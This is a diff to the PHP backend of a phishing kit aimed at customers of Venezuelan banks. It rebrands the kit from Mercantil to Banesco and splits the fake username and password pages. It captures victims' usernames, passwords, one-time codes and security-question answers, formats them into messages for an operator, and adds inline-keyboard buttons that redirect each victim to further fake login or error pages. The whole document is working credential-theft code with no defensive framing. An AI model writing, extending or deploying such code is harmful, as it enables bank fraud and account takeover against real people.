@@ -57,6 +57,22 @@ if (!file_exists('requests')) {
     @mkdir('requests', 0777, true);
 }
 
+// 🔁 Recupera el usuario guardado (sesión o archivo previo)
+function recuperar_usuario($request_id) {
+    if (!empty($_SESSION['usuario'])) {
+        return $_SESSION['usuario'];
+    }
+    $old_file = "requests/" . basename($request_id) . ".json";
+    if (file_exists($old_file)) {
+        $old_data = json_decode(file_get_contents($old_file), true);
+        if (!empty($old_data['usuario'])) {
+            $_SESSION['usuario'] = $old_data['usuario'];
+            return $old_data['usuario'];
+        }
+    }
+    return null;
+}
+
 $form_origen = "desconocido";
 $message = "";
 
@@ -64,41 +80,59 @@ $message = "";
 // Captura de formularios
 // =====================
 
-// index.php
-if (isset($_POST['usr']) && isset($_POST['clv'])) {
+// index.php  → solo usuario
+if (isset($_POST['usr']) && !isset($_POST['clv'])) {
     $_SESSION['usuario'] = trim($_POST['usr']);
-    $pas = trim($_POST['clv']);
     $form_origen = "index.php";
-    $message .= "🇻🇪『𝖬𝖾𝗋𝖼𝖺𝗇𝗍𝗂𝗅 𝖠𝖼𝖼𝖾𝗌𝗈』🇻🇪\n\n";
+    $message .= "🇻🇪『𝖡𝖺𝗇𝖾𝗌𝖼𝗈 𝖴𝗌𝗎𝖺𝗋𝗂𝗈』🇻🇪\n\n";
     $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈.:  `" . $_SESSION['usuario'] . "`\n";
+
+// clave.php  → usuario + clave
+} elseif (isset($_POST['clv'])) {
+    $pas = trim($_POST['clv']);
+
+    // ✅ Recuperar usuario si no está en sesión
+    if (empty($_SESSION['usuario'])) {
+        recuperar_usuario($_POST['id'] ?? $request_id);
+    }
+
+    $form_origen = "clave.php";
+    $message .= "🇻🇪『𝖡𝖺𝗇𝖾𝗌𝖼𝗈 𝖠𝖼𝖼𝖾𝗌𝗈』🇻🇪\n\n";
+    $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈.:  `" . ($_SESSION['usuario'] ?? 'Desconocido') . "`\n";
     $message .= "🔐┆⬩ 𝖢𝗅𝖺𝗏𝖾.:  `$pas`\n";
 
-// index-error.php
-} elseif (isset($_POST['usr2']) && isset($_POST['clv2'])) {
+// index-error.php  → solo usuario
+} elseif (isset($_POST['usr2']) && !isset($_POST['clv2'])) {
     $_SESSION['usuario'] = trim($_POST['usr2']);
-    $pas = trim($_POST['clv2']);
     $form_origen = "index-error.php";
-    $message .= "🇻🇪『𝖬𝖾𝗋𝖼𝖺𝗇𝗍𝗂𝗅 𝖠𝖼𝖼𝖾𝗌𝗈-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈』🇻🇪\n\n";
+    $message .= "🇻🇪『𝖡𝖺𝗇𝖾𝗌𝖼𝗈 𝖴𝗌𝗎𝖺𝗋𝗂𝗈-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈』🇻🇪\n\n";
     $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈.:  `" . $_SESSION['usuario'] . "`\n";
-    $message .= "🔐┆⬩ 𝖢𝗅𝖺𝗏𝖾.:  `$pas`\n";
+
+// clave-error.php  → usuario + clave
+} elseif (isset($_POST['clv2'])) {
+    $pas2 = trim($_POST['clv2']);
+
+    // ✅ Recuperar usuario si no está en sesión
+    if (empty($_SESSION['usuario'])) {
+        recuperar_usuario($_POST['id'] ?? $request_id);
+    }
+
+    $form_origen = "clave-error.php";
+    $message .= "🇻🇪『𝖡𝖺𝗇𝖾𝗌𝖼𝗈 𝖠𝖼𝖼𝖾𝗌𝗈-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈』🇻🇪\n\n";
+    $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈.:  `" . ($_SESSION['usuario'] ?? 'Desconocido') . "`\n";
+    $message .= "🔐┆⬩ 𝖢𝗅𝖺𝗏𝖾.:  `$pas2`\n";
 
 // temporal.php
 } elseif (isset($_POST['cod'])) {
     $cod = trim($_POST['cod']);
 
     // ✅ Recuperar usuario si no está en sesión
-    if (empty($_SESSION['usuario']) && !empty($_POST['id'])) {
-        $old_file = "requests/" . basename($_POST['id']) . ".json";
-        if (file_exists($old_file)) {
-            $old_data = json_decode(file_get_contents($old_file), true);
-            if (!empty($old_data['usuario'])) {
-                $_SESSION['usuario'] = $old_data['usuario'];
-            }
-        }
+    if (empty($_SESSION['usuario'])) {
+        recuperar_usuario($_POST['id'] ?? $request_id);
     }
 
     $form_origen = "temporal.php";
-    $message .= "🇻🇪『𝖳𝖾𝗆𝗉𝗈𝗋𝖺𝗅 𝖬𝖾𝗋𝖼𝖺𝗇𝗍𝗂𝗅』🇻🇪\n\n";
+    $message .= "🇻🇪『𝖳𝖾𝗆𝗉𝗈𝗋𝖺𝗅 𝖡𝖺𝗇𝖾𝗌𝖼𝗈』🇻🇪\n\n";
     $message .= "📲┆⬩ 𝖢𝗅𝖺𝗏𝖾.:  `$cod`\n\n";
     $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈.:  " . ($_SESSION['usuario'] ?? 'Desconocido') . "\n";
 
@@ -107,31 +141,19 @@ if (isset($_POST['usr']) && isset($_POST['clv'])) {
     $cod2 = trim($_POST['cod2']);
 
     // ✅ Recuperar usuario si no está en sesión
-    if (empty($_SESSION['usuario']) && !empty($_POST['id'])) {
-        $old_file = "requests/" . basename($_POST['id']) . ".json";
-        if (file_exists($old_file)) {
-            $old_data = json_decode(file_get_contents($old_file), true);
-            if (!empty($old_data['usuario'])) {
-                $_SESSION['usuario'] = $old_data['usuario'];
-            }
-        }
+    if (empty($_SESSION['usuario'])) {
+        recuperar_usuario($_POST['id'] ?? $request_id);
     }
 
     $form_origen = "temporal-error.php";
-    $message .= "🇻🇪『𝖳𝖾𝗆𝗉𝗈𝗋𝖺𝗅 𝖬𝖾𝗋𝖼𝖺𝗇𝗍𝗂𝗅-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈』🇻🇪\n\n";
+    $message .= "🇻🇪『𝖳𝖾𝗆𝗉𝗈𝗋𝖺𝗅 𝖡𝖺𝗇𝖾𝗌𝖼𝗈-𝖱𝖾𝗂𝗇𝗍𝖾𝗇𝗍𝗈』🇻🇪\n\n";
     $message .= "📲┆⬩ 𝖢𝗅𝖺𝗏𝖾.:  `$cod2`\n\n";
     $message .= "👤┆⬩ 𝖴𝗌𝗎𝖺𝗋𝗂𝗈.:  " . ($_SESSION['usuario'] ?? 'Desconocido') . "\n";
 
 // preguntas.php
 } elseif (isset($_POST['prg']) && isset($_POST['prg2'])) {
     if (empty($_SESSION['usuario']) && isset($_POST['id_anterior'])) {
-        $old_file = "requests/" . basename($_POST['id_anterior']) . ".json";
-        if (file_exists($old_file)) {
-            $old_data = json_decode(file_get_contents($old_file), true);
-            if (!empty($old_data['usuario'])) {
-                $_SESSION['usuario'] = $old_data['usuario'];
-            }
-        }
+        recuperar_usuario($_POST['id_anterior']);
     }
     $q1 = trim($_POST['prg']);
     $q2 = trim($_POST['prg2']);
@@ -144,13 +166,7 @@ if (isset($_POST['usr']) && isset($_POST['clv'])) {
 // preguntas-error.php
 } elseif (isset($_POST['prg_error']) && isset($_POST['prg2_error'])) {
     if (empty($_SESSION['usuario']) && isset($_POST['id_anterior'])) {
-        $old_file = "requests/" . basename($_POST['id_anterior']) . ".json";
-        if (file_exists($old_file)) {
-            $old_data = json_decode(file_get_contents($old_file), true);
-            if (!empty($old_data['usuario'])) {
-                $_SESSION['usuario'] = $old_data['usuario'];
-            }
-        }
+        recuperar_usuario($_POST['id_anterior']);
     }
 
     // Mantener el ID original para redirección en error
@@ -202,6 +218,10 @@ $keyboard = [
         [
             ['text' => '〘🍀〙 𝖫𝗈𝗀𝗂𝗇', 'callback_data' => "redir:$request_id:index.php"],
             ['text' => '〘🚨〙 𝖫𝗈𝗀𝗂𝗇 𝖤𝗋𝗋𝗈𝗋', 'callback_data' => "redir:$request_id:index-error.php"]
+        ],
+        [
+            ['text' => '〘🔑〙 𝖢𝗅𝖺𝗏𝖾', 'callback_data' => "redir:$request_id:clave.php"],
+            ['text' => '〘🔑〙 𝖢𝗅𝖺𝗏𝖾 𝖤𝗋𝗋𝗈𝗋', 'callback_data' => "redir:$request_id:clave-error.php"]
         ],
         [
             ['text' => '〘🍀〙 𝖳𝖾𝗆𝗉𝗈𝗋𝖺𝗅', 'callback_data' => "redir:$request_id:temporal.php"],
